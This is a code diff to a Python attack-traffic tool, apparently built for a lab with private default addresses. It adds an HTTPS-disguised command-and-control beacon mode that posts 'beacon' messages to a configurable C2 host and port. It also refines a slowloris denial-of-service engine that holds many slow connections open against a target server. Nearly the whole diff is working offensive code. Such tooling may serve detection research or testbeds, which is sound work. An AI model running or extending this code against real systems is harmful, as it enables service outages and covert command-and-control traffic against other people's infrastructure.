@@ -285,6 +285,20 @@ def _tls_context():
     return ctx
 
 
+def _c2_port(args):
+    return int(getattr(args, 'c2_port', 9443) or 9443)
+
+
+def _c2_sni(args):
+    return getattr(args, 'sni', None) or getattr(args, 'target', 'c2.victim.local')
+
+
+def _https_beacon_frame(body, sni):
+    return (b'POST /v1/beacon HTTP/1.1\r\nHost: ' + sni.encode()
+            + b'\r\nContent-Type: application/json\r\nContent-Length: '
+            + str(len(body)).encode() + b'\r\nConnection: keep-alive\r\n\r\n' + body)
+
+
 def run_tls(theta, args, deadline):
     ctx = _tls_context()
     rng = random.Random(int(args.seed) + 777)
@@ -305,9 +319,39 @@ def run_tls(theta, args, deadline):
         raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         raw.settimeout(2.0)
         raw.bind((args.source_ip, 0))
-        raw.connect((args.target, 9443))
-        ssock = ctx.wrap_socket(raw, server_hostname=args.target)
+        raw.connect((args.target, _c2_port(args)))
+        ssock = ctx.wrap_socket(raw, server_hostname=_c2_sni(args))
         try:
+            if getattr(args, 'transport', 'raw-tls') == 'https-c2':
+                ok_count = 0
+                ssock.settimeout(2.0)
+                for _ in range(max(1, burst)):
+                    with lock:
+                        counters["attempted"] += 1
+                        seq = counters["attempted"]
+                    payload = {"cmd": "beacon", "seq": seq}
+                    if pad > 0:
+                        payload["pad"] = "x" * pad
+                    frame = _https_beacon_frame((json.dumps(payload) + "\n").encode(), _c2_sni(args))
+                    with lock:
+                        counters["bytes_sent"] += len(frame)
+                    ssock.sendall(frame)
+                    received = b""
+                    try:
+                        while b"\r\n\r\n" not in received and len(received) < 65536:
+                            chunk = ssock.recv(4096)
+                            if not chunk:
+                                break
+                            received += chunk
+                    except (socket.timeout, ssl.SSLError, OSError):
+                        break
+                    if b" 200 " in received.split(b"\r\n", 1)[0]:
+                        ok_count += 1
+                    else:
+                        break
+                with lock:
+                    counters["delivered"] += int(ok_count)
+                return ok_count > 0
             for _ in range(max(1, burst)):
                 with lock:
                     counters["attempted"] += 1
@@ -329,7 +373,7 @@ def run_tls(theta, args, deadline):
                 if not chunk:
                     break
                 received += chunk
-            ok_count = received.count(b'"ok"')
+            ok_count = sum(1 for tok in received.replace(b'"ok"', b'ok').split() if tok == b'ok')
             with lock:
                 counters["delivered"] += int(ok_count)
             return ok_count > 0
@@ -343,12 +387,15 @@ def run_tls(theta, args, deadline):
         raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
         raw.settimeout(2.0)
         raw.bind((args.source_ip, 0))
-        raw.connect((args.target, 9443))
+        raw.connect((args.target, _c2_port(args)))
         with lock:
             counters["dummy_sent"] += 1
-        ssock = ctx.wrap_socket(raw, server_hostname=args.target)
+        ssock = ctx.wrap_socket(raw, server_hostname=_c2_sni(args))
         try:
-            ssock.sendall(b'{"cmd":"ping"}\n')
+            if getattr(args, 'transport', 'raw-tls') == 'https-c2':
+                ssock.sendall(_https_beacon_frame(b'{"cmd":"ping"}\n', _c2_sni(args)))
+            else:
+                ssock.sendall(b'{"cmd":"ping"}\n')
             ssock.recv(4096)
         except Exception:
             pass
@@ -401,6 +448,7 @@ def run_slowloris(theta, args, deadline):
                 "replacements": 0, "bytes_sent": 0, "keepalives": 0,
                 "send_errors": 0}
     reached_full = [False]
+    next_attempt_ts = [0.0]  # reconnect pacing vs saturated server (see attack_slowloris)
 
     class C:
         __slots__ = ("sock", "state", "out", "next_send", "tick", "opened")
@@ -431,6 +479,15 @@ def run_slowloris(theta, args, deadline):
         conns[s.fileno()] = c
         sel.register(s, selectors.EVENT_WRITE, c)
         return c
+
+    def update_events(c):
+        events = selectors.EVENT_WRITE if c.state == 'connecting' else selectors.EVENT_READ
+        if c.state != 'connecting' and c.out:
+            events |= selectors.EVENT_WRITE
+        try:
+            sel.modify(c.sock, events, c)
+        except Exception:
+            pass
 
     def drop(c, was_opened):
         fd = c.sock.fileno()
@@ -471,13 +528,18 @@ def run_slowloris(theta, args, deadline):
             time.sleep(0.01)
     while not STOP.is_set() and time.monotonic() < deadline:
         while len(conns) < target_n and not STOP.is_set() \
-                and time.monotonic() < deadline:
+                and time.monotonic() < deadline and time.monotonic() >= next_attempt_ts[0]:
             if new_attempt() is None:
                 break
+            next_attempt_ts[0] = time.monotonic() + 0.025
         opened = [c for c in conns.values() if c.opened]
         timeout = 0.05
+        wake_ts = next_attempt_ts[0] if len(conns) < target_n else None
         if opened:
-            timeout = max(0.0, min(0.05, min(c.next_send for c in opened) - time.monotonic()))
+            nxt = min(c.next_send for c in opened)
+            wake_ts = nxt if wake_ts is None else min(wake_ts, nxt)
+        if wake_ts is not None:
+            timeout = max(0.01, wake_ts - time.monotonic())
         events = sel.select(timeout)
         now = time.monotonic()
         for key, mask in events:
@@ -498,10 +560,6 @@ def run_slowloris(theta, args, deadline):
                         counters["replacements"] += 1
                     elif sum(1 for x in conns.values() if x.opened) >= target_n:
                         reached_full[0] = True
-                    try:
-                        sel.modify(c.sock, selectors.EVENT_READ | selectors.EVENT_WRITE, c)
-                    except Exception:
-                        pass
                     burst_n = max(1, int(theta["init_burst_headers"]))
                     block = initial_block()
                     step = max(1, len(block) // burst_n)
@@ -510,6 +568,7 @@ def run_slowloris(theta, args, deadline):
                         c.out += chunk
                         counters["bytes_sent"] += len(chunk)
                     c.next_send = now + interval()
+                    update_events(c)
                 continue
             if mask & selectors.EVENT_READ:
                 try:
@@ -539,6 +598,7 @@ def run_slowloris(theta, args, deadline):
                     continue
                 except BlockingIOError:
                     pass
+                update_events(c)
         now = time.monotonic()
         for c in list(conns.values()):
             if c.state != "open":
@@ -559,6 +619,8 @@ def run_slowloris(theta, args, deadline):
                     drop(c, True)
                 except BlockingIOError:
                     pass
+                else:
+                    update_events(c)
     active = sum(1 for c in conns.values() if c.opened)
     for c in list(conns.values()):
         try:
@@ -673,6 +735,9 @@ def build_parser():
     p.add_argument("--calibration", default=None)
     p.add_argument("--target", default="10.10.2.2")
     p.add_argument("--port", type=int, default=8080)
+    p.add_argument("--c2-port", type=int, default=9443)
+    p.add_argument("--transport", choices=["raw-tls", "https-c2"], default="raw-tls")
+    p.add_argument("--sni", default="c2.victim.local")
     p.add_argument("--source-ip", default="10.10.1.2")
     p.add_argument("--seed", type=int, default=42)
     p.add_argument("--count", type=int, default=4,
